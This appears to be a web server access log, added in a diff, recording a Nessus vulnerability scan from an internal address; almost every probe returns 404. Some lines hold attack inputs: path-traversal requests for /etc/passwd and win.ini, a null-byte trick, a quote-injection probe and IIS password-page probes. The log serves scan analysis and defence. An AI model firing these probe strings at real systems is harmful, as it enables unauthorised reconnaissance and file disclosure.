+2026-12-11 13:34:45,828 INFO 10.96.24.11 - "GET /configurations.do HTTP/1.1" 404 -
+2026-12-11 13:34:46,218 INFO 10.96.24.11 - "GET /event/index.do HTTP/1.1" 404 -
+2026-12-11 13:34:46,317 INFO 10.96.24.11 - "GET /help/introduction/release-notes.html HTTP/1.1" 404 -
+2026-12-11 13:34:46,514 INFO 10.96.24.11 - "GET /index.do HTTP/1.1" 404 -
+2026-12-11 13:34:46,533 INFO 10.96.24.11 - "POST /servlet/GetProductVersion HTTP/1.1" 404 -
+2026-12-11 13:34:46,741 INFO 10.96.24.11 - "POST /servlet/GetProductVersion HTTP/1.1" 404 -
+2026-12-11 13:34:47,036 INFO 10.96.24.11 - "POST /servlet/GetProductVersion HTTP/1.1" 404 -
+2026-12-11 13:34:47,041 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:34:47,517 INFO 10.96.24.11 - "GET /stcenter.nsf HTTP/1.1" 404 -
+2026-12-11 13:34:47,624 INFO 10.96.24.11 - "GET /smconf.nsf HTTP/1.1" 404 -
+2026-12-11 13:34:47,831 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:34:48,427 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:34:48,733 INFO 10.96.24.11 - "GET /smadmr5.nsf HTTP/1.1" 404 -
+2026-12-11 13:34:48,733 INFO 10.96.24.11 - "GET /Sametime/buildinfo.txt HTTP/1.1" 404 -
+2026-12-11 13:34:49,028 INFO 10.96.24.11 - "GET /Sametime/domino/html/sametime/buildinfoST75CF1.txt HTTP/1.1" 404 -
+2026-12-11 13:34:49,028 INFO 10.96.24.11 - "GET /smency.nsf HTTP/1.1" 404 -
+2026-12-11 13:34:49,113 INFO 10.96.24.11 - "GET /login/index.php HTTP/1.1" 404 -
+2026-12-11 13:34:49,212 INFO 10.96.24.11 - "GET /smftypes.nsf HTTP/1.1" 404 -
+2026-12-11 13:34:49,439 INFO 10.96.24.11 - "GET /HNAP1/ HTTP/1.1" 404 -
+2026-12-11 13:34:49,531 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:34:49,532 INFO 10.96.24.11 - "GET /smsmvlog.nsf HTTP/1.1" 404 -
+2026-12-11 13:34:49,723 INFO 10.96.24.11 - "GET /mve/help/en/inventory/am_about.html HTTP/1.1" 404 -
+2026-12-11 13:34:49,735 INFO 10.96.24.11 - "GET /smhelp.nsf HTTP/1.1" 404 -
+2026-12-11 13:34:49,925 INFO 10.96.24.11 - "GET /cgi-bin/luci/ HTTP/1.1" 404 -
+2026-12-11 13:34:49,928 INFO 10.96.24.11 - "GET /smmsg.nsf HTTP/1.1" 404 -
+2026-12-11 13:34:49,930 INFO 10.96.24.11 - "GET /api/v1/version HTTP/1.1" 404 -
+2026-12-11 13:34:50,122 INFO 10.96.24.11 - "GET /smtime.nsf HTTP/1.1" 404 -
+2026-12-11 13:34:50,212 INFO 10.96.24.11 - "POST /jsonrpc HTTP/1.1" 404 -
+2026-12-11 13:34:50,321 INFO 10.96.24.11 - "POST /server/service/smsConfigServiceHttpInvoker HTTP/1.1" 404 -
+2026-12-11 13:34:50,517 INFO 10.96.24.11 - "GET /smquar.nsf HTTP/1.1" 404 -
+2026-12-11 13:34:51,036 INFO 10.96.24.11 - "GET /api/v1.0/environment HTTP/1.1" 404 -
+2026-12-11 13:34:51,113 INFO 10.96.24.11 - "GET /mainui/ HTTP/1.1" 404 -
+2026-12-11 13:34:51,114 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:34:51,333 INFO 10.96.24.11 - "GET /vsapres/web20/core/login.aspx HTTP/1.1" 404 -
+2026-12-11 13:34:51,617 INFO 10.96.24.11 - "GET /assets/js/conf/global_config.js HTTP/1.1" 404 -
+2026-12-11 13:34:51,620 INFO 10.96.24.11 - "GET /device HTTP/1.1" 404 -
+2026-12-11 13:34:52,213 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:34:52,425 INFO 10.96.24.11 - "GET /./WEB-INF/ HTTP/1.1" 404 -
+2026-12-11 13:34:52,519 INFO 10.96.24.11 - "GET /invoker/EJBInvokerServlet HTTP/1.1" 404 -
+2026-12-11 13:34:53,020 INFO 10.96.24.11 - "GET /login.html HTTP/1.1" 404 -
+2026-12-11 13:34:53,025 INFO 10.96.24.11 - "GET /web-console/ServerInfo.jsp HTTP/1.1" 404 -
+2026-12-11 13:34:53,026 INFO 10.96.24.11 - "GET /invoker/JMXInvokerServlet HTTP/1.1" 404 -
+2026-12-11 13:34:53,136 INFO 10.96.24.11 - "GET %. HTTP/1.1" 404 -
+2026-12-11 13:34:53,212 WARNING 400 GET /web-console/ServerInfo.jsp%00: embedded null byte
+2026-12-11 13:34:53,212 INFO 10.96.24.11 - "GET /web-console/ServerInfo.jsp%00 HTTP/1.1" 400 -
+2026-12-11 13:34:54,024 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:34:54,120 INFO 10.96.24.11 - "GET /_mt/mt.cgi HTTP/1.1" 404 -
+2026-12-11 13:34:54,414 INFO 10.96.24.11 - "GET /NASApp/nessus/ HTTP/1.1" 404 -
+2026-12-11 13:34:54,433 INFO 10.96.24.11 - "GET /home.seam HTTP/1.1" 404 -
+2026-12-11 13:34:54,613 INFO 10.96.24.11 - "GET /interscan/cgi-bin/FtpSave.dll?I'm%20Here HTTP/1.1" 404 -
+2026-12-11 13:34:54,634 INFO 10.96.24.11 - "GET /NASApp/nessus/ HTTP/1.1" 404 -
+2026-12-11 13:34:54,711 INFO 10.96.24.11 - code 501, message Unsupported method ('NESSUS')
+2026-12-11 13:34:54,711 INFO 10.96.24.11 - "NESSUS / HTTP/1.0" 501 -
+2026-12-11 13:34:55,312 INFO 10.96.24.11 - "GET /ipam/ HTTP/1.1" 404 -
+2026-12-11 13:34:56,015 INFO 10.96.24.11 - "GET /iisprotect/admin/SiteAdmin.ASP?V_SiteName=&V_FirstTab=Groups&V_SecondTab=All&GroupName=nessus HTTP/1.1" 404 -
+2026-12-11 13:34:56,214 INFO 10.96.24.11 - "GET /NULL.ida HTTP/1.1" 404 -
+2026-12-11 13:34:56,317 INFO 10.96.24.11 - "GET /niet1578351398 HTTP/1.1" 404 -
+2026-12-11 13:34:56,319 INFO 10.96.24.11 - "GET /iisprotect/admin/SiteAdmin.ASP?V_SiteName=&V_FirstTab=Groups&V_SecondTab=All&GroupName=nessus' HTTP/1.1" 404 -
+2026-12-11 13:34:56,515 INFO 10.96.24.11 - "GET /iisadmpwd/aexp.htr HTTP/1.1" 404 -
+2026-12-11 13:34:56,816 INFO 10.96.24.11 - "GET /query.idq?CiTemplate=../../../../../winnt/win.ini HTTP/1.1" 404 -
+2026-12-11 13:34:56,819 INFO 10.96.24.11 - "GET /iisadmpwd/aexp2.htr HTTP/1.1" 404 -
+2026-12-11 13:34:56,916 INFO 10.96.24.11 - "GET /query.idq?CiTemplate=../../../../../winnt/win.ini%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20 HTTP/1.1" 404 -
+2026-12-11 13:34:57,012 INFO 10.96.24.11 - "GET /iisadmpwd/aexp2b.htr HTTP/1.1" 404 -
+2026-12-11 13:34:57,129 INFO 10.96.24.11 - "GET /igsponsor HTTP/1.1" 404 -
+2026-12-11 13:34:57,213 INFO 10.96.24.11 - "GET /iisadmpwd/aexp3.htr HTTP/1.1" 404 -
+2026-12-11 13:34:57,222 INFO 10.96.24.11 - "GET /niet432192705. HTTP/1.1" 404 -
+2026-12-11 13:34:57,324 INFO 10.96.24.11 - "GET /mail/ HTTP/1.1" 404 -
+2026-12-11 13:34:57,327 INFO 10.96.24.11 - "GET /iisadmpwd/aexp4.htr HTTP/1.1" 404 -
+2026-12-11 13:34:57,513 INFO 10.96.24.11 - "GET /iisadmpwd/aexp4b.htr HTTP/1.1" 404 -
+2026-12-11 13:34:58,012 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:34:58,121 INFO 10.96.24.11 - "GET /builtin/index.html HTTP/1.1" 404 -
+2026-12-11 13:34:58,313 INFO 10.96.24.11 - "GET // HTTP/1.1" 200 -
+2026-12-11 13:34:58,421 INFO 10.96.24.11 - "GET /cgi-bin/com5.pl HTTP/1.1" 404 -
+2026-12-11 13:34:58,519 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:34:58,825 INFO 10.96.24.11 - code 400, message Bad request syntax ("\x16\x03\x01\x02\x00\x01\x00\x01ü\x03\x03\x0eÆúx\x8b\x01\x82åwóô¶uÄm\x11\x8f3ò\x0e\x0f\x06¡¿Wì»NWN\x11ï\x00\x00ÈÀ,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-11 13:34:58,826 INFO 10.96.24.11 - "  üÆúxåwóô¶uÄm3ò¡¿Wì»NWNï  ÈÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-11 13:34:59,013 INFO 10.96.24.11 - "GET /rcladmin/js/art_i18n/nls/art_i18n.js HTTP/1.1" 404 -
+2026-12-11 13:34:59,029 INFO 10.96.24.11 - "GET /rdweb/login/login.html HTTP/1.1" 404 -
+2026-12-11 13:34:59,229 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:34:59,417 INFO 10.96.24.11 - "GET /ibmmq/console/login.html HTTP/1.1" 404 -
+2026-12-11 13:34:59,429 INFO 10.96.24.11 - "GET /jts/ HTTP/1.1" 404 -
+2026-12-11 13:34:59,527 INFO 10.96.24.11 - "GET /console/logon.jsp HTTP/1.1" 404 -
+2026-12-11 13:34:59,528 INFO 10.96.24.11 - "GET /ibmmq/console/nls/en/strings.json HTTP/1.1" 404 -
+2026-12-11 13:34:59,724 INFO 10.96.24.11 - "GET /admin.cgi HTTP/1.1" 404 -
+2026-12-11 13:34:59,727 INFO 10.96.24.11 - "GET /dp/login.xml HTTP/1.1" 404 -
+2026-12-11 13:34:59,913 INFO 10.96.24.11 - "GET /console/login.jsp HTTP/1.1" 404 -
+2026-12-11 13:34:59,925 INFO 10.96.24.11 - "GET /albatross/A3Suite HTTP/1.1" 404 -
+2026-12-11 13:35:00,118 INFO 10.96.24.11 - "GET /shared/userlogin.php HTTP/1.1" 404 -
+2026-12-11 13:35:00,218 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:00,222 INFO 10.96.24.11 - "GET /trc HTTP/1.1" 404 -
+2026-12-11 13:35:00,425 INFO 10.96.24.11 - "GET /aspera/faspex/login/new?local=true HTTP/1.1" 404 -
+2026-12-11 13:35:00,726 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:00,931 INFO 10.96.24.11 - "GET /%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd HTTP/1.1" 404 -
+2026-12-11 13:35:01,012 INFO 10.96.24.11 - "GET /~nobody/etc/passwd HTTP/1.1" 404 -
+2026-12-11 13:35:01,034 INFO 10.96.24.11 - code 501, message Unsupported method ('HEAD')
+2026-12-11 13:35:01,034 INFO 10.96.24.11 - "HEAD / HTTP/1.1" 501 -
+2026-12-11 13:35:01,234 INFO 10.96.24.11 - code 505, message Invalid HTTP version (2.0)
+2026-12-11 13:35:01,234 INFO 10.96.24.11 - "PRI * HTTP/2.0" 505 -
+2026-12-11 13:35:01,418 INFO 10.96.24.11 - "GET /remotesupport/rest/productinfo HTTP/1.1" 404 -
+2026-12-11 13:35:01,616 INFO 10.96.24.11 - "GET // HTTP/1.1" 200 -
+2026-12-11 13:35:01,624 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:01,914 INFO 10.96.24.11 - "GET /SiteScope/ HTTP/1.1" 404 -
+2026-12-11 13:35:02,420 INFO 10.96.24.11 - "GET /js/hpsum/hpsum-version.js HTTP/1.1" 404 -
+2026-12-11 13:35:02,526 INFO 10.96.24.11 - "GET /oo/ HTTP/1.1" 404 -
+2026-12-11 13:35:02,530 INFO 10.96.24.11 - "GET /xmldata?item=all HTTP/1.1" 404 -
+2026-12-11 13:35:02,629 INFO 10.96.24.11 - "GET /js/hpsum/hpsum-version.js HTTP/1.1" 404 -
+2026-12-11 13:35:02,914 INFO 10.96.24.11 - "GET /nnm/main HTTP/1.1" 404 -
+2026-12-11 13:35:03,013 INFO 10.96.24.11 - "GET /imc HTTP/1.1" 404 -
+2026-12-11 13:35:03,020 INFO 10.96.24.11 - "GET /js/hpsum/hpsum-version.js HTTP/1.1" 404 -
+2026-12-11 13:35:03,421 INFO 10.96.24.11 - "GET /autopass/login_input HTTP/1.1" 404 -
+2026-12-11 13:35:04,021 INFO 10.96.24.11 - "GET /js/hpsum/hpsum-version.js HTTP/1.1" 404 -
+2026-12-11 13:35:04,320 INFO 10.96.24.11 - "GET /hazelcast/rest/cluster HTTP/1.1" 404 -
+2026-12-11 13:35:04,333 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:04,335 INFO 10.96.24.11 - "GET /js/hpsum/hpsum-version.js HTTP/1.1" 404 -
+2026-12-11 13:35:04,515 INFO 10.96.24.11 - "GET /public/ HTTP/1.1" 404 -
+2026-12-11 13:35:04,714 INFO 10.96.24.11 - "GET /com/novell/webaccess/WebAccessUninstall.ini HTTP/1.1" 404 -
+2026-12-11 13:35:04,812 INFO 10.96.24.11 - "GET /servlet/webacc?error=webacc HTTP/1.1" 404 -
+2026-12-11 13:35:04,925 INFO 10.96.24.11 - "GET /portal HTTP/1.1" 404 -
+2026-12-11 13:35:05,317 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:35:05,424 INFO 10.96.24.11 - "GET /administrator.cgi HTTP/1.1" 404 -
+2026-12-11 13:35:05,813 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:35:06,526 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:06,612 INFO 10.96.24.11 - "GET /about/ HTTP/1.1" 404 -
+2026-12-11 13:35:07,519 INFO 10.96.24.11 - "GET /portal/loginpage.aspx HTTP/1.1" 404 -
+2026-12-11 13:35:07,618 INFO 10.96.24.11 - "GET /portal/loginpage.aspx HTTP/1.1" 404 -
+2026-12-11 13:35:07,626 INFO 10.96.24.11 - "GET /users/sign_in HTTP/1.1" 404 -
+2026-12-11 13:35:07,914 INFO 10.96.24.11 - "GET /setup HTTP/1.1" 404 -
+2026-12-11 13:35:08,018 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:08,027 INFO 10.96.24.11 - "GET /archiverspaapi/api/product HTTP/1.1" 404 -
+2026-12-11 13:35:08,124 INFO 10.96.24.11 - "GET /console/portal/ HTTP/1.1" 404 -
+2026-12-11 13:35:08,218 INFO 10.96.24.11 - "GET /WEB-INF./web.xml HTTP/1.1" 404 -
+2026-12-11 13:35:08,226 INFO 10.96.24.11 - "GET /ews/index.htm HTTP/1.1" 404 -
+2026-12-11 13:35:08,229 INFO 10.96.24.11 - "GET /console/login.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:08,429 INFO 10.96.24.11 - "GET /_vti_bin/shtml.dll/_vti_rpc HTTP/1.1" 404 -
+2026-12-11 13:35:08,620 INFO 10.96.24.11 - "GET /_vti_bin/fpcount.exe HTTP/1.1" 404 -
+2026-12-11 13:35:08,713 INFO 10.96.24.11 - "GET /goanywhere/auth/Login.xhtml HTTP/1.1" 404 -
+2026-12-11 13:35:08,819 INFO 10.96.24.11 - "GET /workflow/servlet/ftpservlet HTTP/1.1" 404 -
+2026-12-11 13:35:08,911 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:35:09,015 INFO 10.96.24.11 - code 400, message Bad request version ("Y\x86ü«£W9¶\x00Ö\x13\x02\x13\x03\x13\x01\x13\x04\x13\x05À,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-11 13:35:09,015 INFO 10.96.24.11 - " CY4uß,{Å-y4Vø¦Ï¡ëô=æßo` «ª­å&ì2²lä0c=òÐT. Yü«£W9¶ ÖÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-11 13:35:09,239 INFO 10.96.24.11 - "GET /ng/ HTTP/1.1" 404 -
+2026-12-11 13:35:09,313 INFO 10.96.24.11 - code 400, message Bad HTTP/0.9 request type ('\x16\x03\x01\x06\x8e\x01\x00\x06\x8a\x03\x03æ]ÔQ')
+2026-12-11 13:35:09,313 INFO 10.96.24.11 - " æ]ÔQ§eî7bCQ²®#ÙÆíÀòô" 400 -
+2026-12-11 13:35:09,315 INFO 10.96.24.11 - "GET /gui/i18n/messages.en.json HTTP/1.1" 404 -
+2026-12-11 13:35:09,432 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:09,521 INFO 10.96.24.11 - "GET /fortisandbox/ HTTP/1.1" 404 -
+2026-12-11 13:35:09,524 INFO 10.96.24.11 - "GET /ui/ HTTP/1.1" 404 -
+2026-12-11 13:35:09,621 INFO 10.96.24.11 - "GET /system/console?version=1.5 HTTP/1.1" 404 -
+2026-12-11 13:35:09,725 INFO 10.96.24.11 - "GET /f360/login.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:09,823 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:09,917 INFO 10.96.24.11 - "GET /images/login_top.gif HTTP/1.1" 404 -
+2026-12-11 13:35:10,026 INFO 10.96.24.11 - "GET //login.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:10,222 INFO 10.96.24.11 - "GET /login/ HTTP/1.1" 404 -
+2026-12-11 13:35:10,524 INFO 10.96.24.11 - "GET /images/logon_merge.gif HTTP/1.1" 404 -
+2026-12-11 13:35:10,727 INFO 10.96.24.11 - code 400, message Bad request version ("\x00Ö\x13\x02\x13\x03\x13\x01\x13\x04\x13\x05À,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-11 13:35:10,728 INFO 10.96.24.11 - " öi\ ê!Ýb	5e6³;Ð§àµyëÌ\÷¥17 ¹>FühÁú5Åå1lÍf¦Ò}7Ô7¼¥ØÏ ÖÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-11 13:35:11,122 INFO 10.96.24.11 - "GET /features HTTP/1.1" 404 -
+2026-12-11 13:35:11,418 INFO 10.96.24.11 - "GET /login HTTP/1.1" 404 -
+2026-12-11 13:35:11,520 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:11,630 INFO 10.96.24.11 - "GET /buglist.cgi HTTP/1.1" 404 -
+2026-12-11 13:35:11,917 INFO 10.96.24.11 - "GET /431cb5237001e73e794398e4fa3cf660/css/main-green.css HTTP/1.1" 404 -
+2026-12-11 13:35:11,927 INFO 10.96.24.11 - "GET //login/login HTTP/1.1" 404 -
+2026-12-11 13:35:11,929 INFO 10.96.24.11 - "GET /fpui/jsp/login.jsp HTTP/1.1" 404 -
+2026-12-11 13:35:12,112 INFO 10.96.24.11 - "GET /robots.txt HTTP/1.1" 404 -
+2026-12-11 13:35:12,428 INFO 10.96.24.11 - "GET /acopia/ HTTP/1.1" 404 -
+2026-12-11 13:35:12,515 INFO 10.96.24.11 - "GET /ui/login/ HTTP/1.1" 404 -
+2026-12-11 13:35:12,626 INFO 10.96.24.11 - "GET /my.policy HTTP/1.1" 404 -
+2026-12-11 13:35:12,720 INFO 10.96.24.11 - "GET /eonapi/getAuthenticationStatus HTTP/1.1" 404 -
+2026-12-11 13:35:12,733 INFO 10.96.24.11 - code 400, message Bad HTTP/0.9 request type ('\x16\x03\x01\x02\x00\x01\x00\x01ü\x03\x03À÷òbòTO"z?Ð\x89WåüÅ«Ûr\x95±\\-¤\x0e)')
+2026-12-11 13:35:12,734 INFO 10.96.24.11 - "  üÀ÷òbòTO"z?ÐWåüÅ«Ûr±\-¤)UM3îl  ÈÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-11 13:35:13,022 INFO 10.96.24.11 - code 400, message Bad request syntax ("\x16\x03\x01\x02\x00\x01\x00\x01ü\x03\x03xúO\x80`æ\x9b\x7fî«eÿ¢±¥fSà×®òn\xadNåÓtfõÓc§\x00\x00ÈÀ,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-11 13:35:13,022 INFO 10.96.24.11 - "  üxúO`æî«eÿ¢±¥fSà×®òn­NåÓtfõÓc§  ÈÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-11 13:35:13,125 INFO 10.96.24.11 - "GET /login.web HTTP/1.1" 404 -
+2026-12-11 13:35:13,132 INFO 10.96.24.11 - "GET /? HTTP/1.1" 200 -
+2026-12-11 13:35:13,220 INFO 10.96.24.11 - "POST /spipe?Source=nessus HTTP/1.0" 404 -
+2026-12-11 13:35:13,629 INFO 10.96.24.11 - "GET /PUBLIC/ADMIN/INDEX.HTM HTTP/1.1" 404 -
+2026-12-11 13:35:13,722 INFO 10.96.24.11 - "GET /SE/appInfo.xml HTTP/1.1" 404 -
+2026-12-11 13:35:13,812 INFO 10.96.24.11 - "GET /RSAarcher/Default.aspx HTTP/1.1" 404 -
+2026-12-11 13:35:14,021 INFO 10.96.24.11 - "GET /SE/EMC_SE.swf HTTP/1.1" 404 -
+2026-12-11 13:35:14,022 INFO 10.96.24.11 - "GET /dtlt/home.html HTTP/1.1" 404 -
+2026-12-11 13:35:14,026 INFO 10.96.24.11 - "GET /RSAarcher/Default.asp HTTP/1.1" 404 -
+2026-12-11 13:35:14,213 INFO 10.96.24.11 - "GET /SE/EMC_SE.swf HTTP/1.1" 404 -
+2026-12-11 13:35:14,926 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:15,013 INFO 10.96.24.11 - "GET /IPCamDesc.xml HTTP/1.1" 404 -
+2026-12-11 13:35:15,015 INFO 10.96.24.11 - "GET /desktop/ HTTP/1.1" 404 -
+2026-12-11 13:35:15,423 INFO 10.96.24.11 - "GET /web/ HTTP/1.1" 404 -
+2026-12-11 13:35:15,424 INFO 10.96.24.11 - "GET /Vl4BzQnf.ashx HTTP/1.1" 404 -
+2026-12-11 13:35:15,612 INFO 10.96.24.11 - "GET /dezAjrKx.ashx HTTP/1.1" 404 -
+2026-12-11 13:35:16,018 INFO 10.96.24.11 - "GET /DFTPbxq_.aspx HTTP/1.1" 404 -
+2026-12-11 13:35:16,212 INFO 10.96.24.11 - "GET /J2AXNnFl.aspx HTTP/1.1" 404 -
+2026-12-11 13:35:16,824 INFO 10.96.24.11 - "GET /syslog.htm HTTP/1.1" 404 -
+2026-12-11 13:35:16,921 INFO 10.96.24.11 - "GET /exEGofeJ.asmx HTTP/1.1" 404 -
+2026-12-11 13:35:17,016 INFO 10.96.24.11 - "GET /nkMBP_ZB.asmx HTTP/1.1" 404 -
+2026-12-11 13:35:17,128 INFO 10.96.24.11 - "GET /cgi/mid.cgi HTTP/1.1" 404 -
+2026-12-11 13:35:17,528 INFO 10.96.24.11 - "GET /user/login HTTP/1.1" 404 -
+2026-12-11 13:35:17,533 INFO 10.96.24.11 - "GET /2tNDoq2t.rem HTTP/1.1" 404 -
+2026-12-11 13:35:17,720 INFO 10.96.24.11 - "GET /probe/probeInfo HTTP/1.1" 404 -
+2026-12-11 13:35:18,414 INFO 10.96.24.11 - "GET /TessTNUg.soap HTTP/1.1" 404 -
+2026-12-11 13:35:18,434 INFO 10.96.24.11 - "GET /devinfo.xml HTTP/1.1" 404 -
+2026-12-11 13:35:18,833 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:18,916 INFO 10.96.24.11 - "GET /mUypdczd.aspx HTTP/1.1" 404 -
+2026-12-11 13:35:19,224 INFO 10.96.24.11 - "GET /js/webcfg.js HTTP/1.1" 404 -
+2026-12-11 13:35:19,518 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:19,519 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:19,730 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:19,833 INFO 10.96.24.11 - code 505, message Invalid HTTP version (2.0)
+2026-12-11 13:35:19,833 INFO 10.96.24.11 - "PRI * HTTP/2.0" 505 -
+2026-12-11 13:35:20,015 INFO 10.96.24.11 - code 400, message Bad request syntax ("\x16\x03\x01\x02\x00\x01\x00\x01ü\x03\x03Å¤7ç÷{\x0f\x9cdL\\F\x02\x93×Æï§£\x15\x9bu\x8c;ï\x91È¯)Ï\x86\x9d\x00\x00ÈÀ,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-11 13:35:20,016 INFO 10.96.24.11 - "POST /storageevent/CompellentStorageEventServices HTTP/1.1" 404 -
+2026-12-11 13:35:20,016 INFO 10.96.24.11 - "  üÅ¤7ç÷{dL\F×Æï§£u;ïÈ¯)Ï  ÈÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-11 13:35:20,316 INFO 10.96.24.11 - "GET /api HTTP/1.1" 404 -
+2026-12-11 13:35:20,719 INFO 10.96.24.11 - "GET /servlet/UDataArea?plugin=com.dell.oma.webplugins.AboutWebPlugin HTTP/1.1" 404 -
+2026-12-11 13:35:20,720 INFO 10.96.24.11 - "GET /about HTTP/1.1" 404 -
+2026-12-11 13:35:20,833 INFO 10.96.24.11 - "GET /common/about.php HTTP/1.1" 404 -
+2026-12-11 13:35:21,020 INFO 10.96.24.11 - "GET /UDataArea?plugin=com.dell.oma.webplugins.AboutWebPlugin HTTP/1.1" 404 -
+2026-12-11 13:35:21,128 INFO 10.96.24.11 - "GET /ddem/rest/auth/info HTTP/1.1" 404 -
+2026-12-11 13:35:21,513 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:21,613 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
+2026-12-11 13:35:21,614 INFO 10.96.24.11 - "GET /management/login HTTP/1.1" 404 -
+2026-12-11 13:35:21,718 INFO 10.96.24.11 - "GET /devinfo?area=notice|net|version HTTP/1.1" 404 -
+2026-12-11 13:35:21,834 INFO 10.96.24.11 - "GET /Loginhandler/Login HTTP/1.1" 404 -
+2026-12-11 13:35:21,837 INFO 10.96.24.11 - "GET / HTTP/1.1" 200 -
